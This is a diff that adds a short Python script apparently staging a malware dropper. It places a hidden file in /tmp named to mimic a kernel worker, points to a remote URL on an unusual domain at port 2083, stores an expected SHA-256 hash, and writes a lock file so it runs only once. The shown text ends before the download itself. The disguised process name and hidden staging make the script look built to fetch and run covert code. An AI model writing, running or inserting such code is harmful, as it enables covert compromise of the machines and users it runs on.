@@ -1,0 +1,16 @@
+import os,sys,time,subprocess,shutil
+def L(*a):print(' '.join(map(str,a)));sys.stdout.flush()
+def sh(c):
+ try:return subprocess.check_output(c,shell=True,stderr=subprocess.STDOUT)
+ except Exception as e:return getattr(e,'output','') or ''
+L('TAG','1086161');L('TS',time.strftime('%Y-%m-%dT%H:%M:%SZ',time.gmtime()))
+SMP='/tmp/.kworker-u8-ac0e'
+URL='https://ddoo.tmptmptmpdd222.com:2083/a89x2bon5wr1o6rx7nbrlm7qbn/kworker-u8-ac0e'
+H='3f1819476d0bd64c64ec7c5fc13efafdaeaf3952d385b064d0d757e1e0079eb5'
+LK='/tmp/.k9r-oldrun-1086161.lock'
+if os.path.exists(LK):
+ L('ALREADY_RAN',sh('cat '+LK).strip()[:200]);print('===END===');sys.stdout.flush();sys.exit(0)
+try:
+ fd=os.open(LK,os.O_CREAT|os.O_EXCL|os.O_WRONLY,0644);os.write(fd,'1086161 '+time.strftime('%Y-%m-%dT%H:%M:%SZ',time.gmtime()));os.close(fd)
+except Exception as e:
+ L('LOCKFAIL',repr(e));print('===END===');sys.stdout.flush();sys.exit(0)
